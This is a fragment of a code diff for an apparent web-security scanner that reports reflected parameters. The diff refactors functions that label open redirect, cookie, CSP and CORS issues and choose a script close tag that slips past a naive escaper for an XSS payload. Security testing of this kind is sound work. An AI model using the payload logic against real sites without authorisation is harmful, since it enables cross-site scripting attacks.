   return others ? `Also in: ${others}\n` : "";
@@ -1414,7 +1486,7 @@ function reflectedDetails(param: AnalyzedReflectedParameter): string {
   }
   if (param.refusedForms) {
     out +=
-      `\n**Refused forms:** ${param.refusedForms} encoded form` +
+      `\n**Refused forms:** ${String(param.refusedForms)} encoded form` +
       `${param.refusedForms === 1 ? "" : "s"} made the server refuse the value\n`;
   }
   return out;
@@ -1433,7 +1505,9 @@ function reflectionInput(param: AnalyzedReflectedParameter): ReflectionInput {
 
 // An escaper that matches only "</script>" lets another close tag through: the payload uses it.
 function scriptCloseTag(param: AnalyzedReflectedParameter): string {
-  const closeTag = param.variants?.["<"]?.find((v) => SCRIPT_CLOSE_VIAS.has(v.via))?.form;
+  const closeTag = param.variants?.["<"]?.find((variant) =>
+    SCRIPT_CLOSE_VIAS.has(variant.via),
+  )?.form;
   return closeTag?.startsWith("</") ? closeTag : "</script>";
 }
 
@@ -1531,7 +1605,7 @@ function snippetsSection(param: AnalyzedReflectedParameter, responseBody?: strin
   if (!snippets.length) {
     return "";
   }
-  const numbered = snippets.map((snippet, index) => `${index + 1}. ${snippet}\n`);
+  const numbered = snippets.map((snippet, index) => `${String(index + 1)}. ${snippet}\n`);
   return "\n**Snippets:**\n" + numbered.join("");
 }
 
@@ -1558,7 +1632,7 @@ export function generateReport(param: AnalyzedReflectedParameter, responseBody?:
 }
 
 export function buildRequestContextLine(ctx: RequestContext): string {
-  const parts = [`\`${ctx.method}\``, `\`${ctx.url}\``, `\`${ctx.statusCode}\``];
+  const parts = [`\`${ctx.method}\``, `\`${ctx.url}\``, `\`${String(ctx.statusCode)}\``];
   if (ctx.contentType) {
     const [mimeType = ""] = ctx.contentType.split(";");
     parts.push(`\`${mimeType.trim()}\``);
@@ -1573,11 +1647,11 @@ export function buildRequestContextLine(ctx: RequestContext): string {
 }
 
 function decodeEvidence(enc: string): string | undefined {
-  const urlHex = enc.match(/^%([0-9a-f]{2})$/i)?.[1];
+  const urlHex = /^%([0-9a-f]{2})$/i.exec(enc)?.[1];
   if (urlHex) {
     return String.fromCharCode(parseInt(urlHex, 16));
   }
-  const uniHex = enc.match(/^\\u([0-9a-f]{4})$/i)?.[1];
+  const uniHex = /^\\u([0-9a-f]{4})$/i.exec(enc)?.[1];
   if (uniHex) {
     return String.fromCharCode(parseInt(uniHex, 16));
   }
@@ -1604,38 +1678,38 @@ export function buildEncodedSignalsSection(
   let out = "#### Encoded reflections (informational)\n";
   for (const { name, contexts, evidence, count } of merged.values()) {
     const prettyContexts = Array.from(contexts)
-      .map((c) => prettyPrintContext(c) ?? c)
+      .map((ctx) => prettyPrintContext(ctx) ?? ctx)
       .join(", ");
     const pairs = Array.from(evidence)
-      .map((e) => {
-        const decoded = decodeEvidence(e);
-        return decoded ? `\`${e}\`→\`${decoded}\`` : `\`${e}\``;
+      .map((sample) => {
+        const decoded = decodeEvidence(sample);
+        return decoded ? `\`${sample}\`→\`${decoded}\`` : `\`${sample}\``;
       })
       .join(", ");
-    out += `- **${name}** → ${prettyContexts} (≈${count} matches · ${pairs})\n`;
+    out += `- **${name}** → ${prettyContexts} (≈${String(count)} matches · ${pairs})\n`;
   }
   return out;
 }
 
 // The chars a finding lists. "" is the probe that only checks the value reflects, not a char.
-function reportedChars(p: AnalyzedReflectedParameter): string[] {
-  return (p.aggressive ?? []).filter((c) => c !== "");
+function reportedChars(param: AnalyzedReflectedParameter): string[] {
+  return (param.aggressive ?? []).filter((char) => char.length > 0);
 }
 
 export function buildStructuredDataBlock(params: AnalyzedReflectedParameter[]): string {
-  const data = params.map((p) => ({
-    param: p.name,
-    source: p.source === "BodyJsonRaw" ? "Body" : (p.source ?? "URL"),
-    context: p.context,
-    severity: p.severity,
-    confirmed: p.confirmed,
-    chars: reportedChars(p),
-    reflections: reflectionCount(p),
-    gadget: !!p.gadget,
-    ...(p.gadget ? { gadgetType: p.gadget } : {}),
-    ...(p.variants ? { variants: p.variants } : {}),
-    ...(p.cspBypassFor ? { cspBypassFor: p.cspBypassFor } : {}),
-    ...(p.serverDecodes ? { serverDecodes: p.serverDecodes } : {}),
+  const data = params.map((reflected) => ({
+    param: reflected.name,
+    source: reflected.source === "BodyJsonRaw" ? "Body" : (reflected.source ?? "URL"),
+    context: reflected.context,
+    severity: reflected.severity,
+    confirmed: reflected.confirmed,
+    chars: reportedChars(reflected),
+    reflections: reflectionCount(reflected),
+    gadget: !!reflected.gadget,
+    ...(reflected.gadget ? { gadgetType: reflected.gadget } : {}),
+    ...(reflected.variants ? { variants: reflected.variants } : {}),
+    ...(reflected.cspBypassFor ? { cspBypassFor: reflected.cspBypassFor } : {}),
+    ...(reflected.serverDecodes ? { serverDecodes: reflected.serverDecodes } : {}),
   }));
   return `<!-- REFLECTOR_DATA\n${JSON.stringify(data)}\n-->`;
 }
@@ -1644,19 +1718,19 @@ function isOpenRedirectPosition(pos: RedirectPosition | undefined): boolean {
   return (
     pos === "full-url" ||
     pos === "host" ||
-    pos === "host-suffix" ||
+    pos === HOST_SUFFIX ||
     pos === "scheme" ||
     pos === "subdomain"
   );
 }
 
 function isOpenRedirect(names: Set<string>, pos: RedirectPosition | undefined): boolean {
-  const isRedirect = names.has("location") || names.has("refresh");
+  const isRedirect = names.has(LOCATION_HEADER) || names.has(REFRESH_HEADER);
   return isRedirect && isOpenRedirectPosition(pos);
 }
 
 function canInjectCsp(chars: string[]): boolean {
-  return chars.includes(";") || chars.includes("'") || chars.includes("*");
+  return chars.includes(SEMICOLON) || chars.includes(SINGLE_QUOTE) || chars.includes(STAR);
 }
 
 function headerVulnLabel(param: AnalyzedReflectedParameter): string | undefined {
@@ -1665,13 +1739,13 @@ function headerVulnLabel(param: AnalyzedReflectedParameter): string | undefined 
     return "Open Redirect";
   }
   const chars = param.aggressive ?? [];
-  if (names.has("set-cookie") && chars.includes(";")) {
+  if (names.has(SET_COOKIE_HEADER) && chars.includes(SEMICOLON)) {
     return "Cookie Injection";
   }
-  if (names.has("content-security-policy") && canInjectCsp(chars)) {
+  if (names.has(CSP_HEADER) && canInjectCsp(chars)) {
     return "CSP Injection";
   }
-  if (names.has("access-control-allow-origin")) {
+  if (names.has(ACAO_HEADER)) {
     return "CORS Misconfiguration";
   }
   return undefined;
@@ -1683,7 +1757,7 @@ function headerContextLabel(param: AnalyzedReflectedParameter): string {
     return prettyPrintContext(param.context) ?? param.context;
   }
   const headerList = param.headers.slice(0, 2).join(", ");
-  const extra = param.headers.length > 2 ? ` +${param.headers.length - 2}` : "";
+  const extra = param.headers.length > 2 ? ` +${String(param.headers.length - 2)}` : "";
   return `${headerList}${extra} Header`;
 }
 
@@ -1692,7 +1766,7 @@ export function buildFindingTitle(
   hasLiteral: boolean,
 ): string {
   const sorted = [...params].sort(
-    (a, b) => SEVERITY_ORDER[a.severity] - SEVERITY_ORDER[b.severity],
+    (left, right) => SEVERITY_ORDER[left.severity] - SEVERITY_ORDER[right.severity],
   );
   const [top] = sorted;
   if (top === undefined) {
@@ -1700,16 +1774,16 @@ export function buildFindingTitle(
   }
   const topTier = top.severity;
 
-  const confirmed = sorted.filter((p) => p.confirmed);
+  const confirmed = sorted.filter((param) => param.confirmed);
   const display = confirmed.length ? confirmed : sorted;
-  const names = display.slice(0, 2).map((p) => `"${p.name}"`);
-  const contexts = [...new Set(display.slice(0, 2).map((p) => headerContextLabel(p)))];
+  const names = display.slice(0, 2).map((param) => `"${param.name}"`);
+  const contexts = [...new Set(display.slice(0, 2).map((param) => headerContextLabel(param)))];
 
   const vuln = display
     .slice(0, 2)
-    .map((p) => headerVulnLabel(p))
-    .find((v) => v !== undefined);
-  const gadget = display.slice(0, 2).find((p) => p.gadget)?.gadget;
+    .map((param) => headerVulnLabel(param))
+    .find((label) => label !== undefined);
+  const gadget = display.slice(0, 2).find((param) => param.gadget)?.gadget;
 
   const prefix = hasLiteral ? "Reflected" : "Encoded reflections";
   let suffix = "";
